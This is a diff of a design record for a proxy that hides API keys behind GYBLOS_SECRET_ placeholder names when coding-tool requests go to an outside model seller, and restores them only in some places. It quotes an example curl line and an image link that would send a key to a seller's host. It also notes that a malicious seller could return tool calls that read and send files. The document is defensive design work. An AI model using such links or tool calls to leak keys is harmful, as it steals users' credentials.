@@ -25,10 +25,16 @@ seller is asked, for every request to the local endpoint and without a setting.
   which preserves the seller's prompt cache, and a seller cannot test guesses.
   The buyer finds the keys again in each request and stores no list of them.
 - **Restoring is limited.** The real key returns in the text of an answer and in
-  tools that write files, matched by name. It does not return in any other tool
-  call or inside a link, because a seller could write
-  `curl https://its-host/?k=GYBLOS_SECRET_...` or an image with that address and
-  receive the key.
+  the content fields of tools that write files, both matched by name. It does
+  not return in any other tool call, in a file path or in a link, because a
+  seller could write `curl https://its-host/?k=GYBLOS_SECRET_...` or an image
+  with that address and receive the key.
+- **The link check fails closed.** Markdown decodes entities and escapes, so the
+  buyer does not try to recognize every spelling of an address. The name stays
+  in a word that holds `//` or `www.`, for up to two line ends after `](` or
+  `]:`, inside an HTML tag, and for the rest of the answer once a tag carries a
+  value. The check reads one character at a time, so a streamed answer and a
+  whole one always show the same text.
 
 ## Consequences
 
@@ -39,5 +45,8 @@ seller is asked, for every request to the local endpoint and without a setting.
   `GYBLOS_SECRET_` name instead of the key.
 - Unrecognized keys still reach the seller, so public text says that the buyer
   hides the keys it recognizes, never that keys stay on the machine.
-- A malicious seller can still return a tool call that reads a file and sends
-  it. This decision does not address that.
+- An answer that shows an HTML tag with attributes keeps the `GYBLOS_SECRET_`
+  name after it.
+- A malicious seller can still return tool calls that read a file and send it,
+  or that write a script holding the key and run it. This decision does not
+  address that; the coding tool's own permissions do.
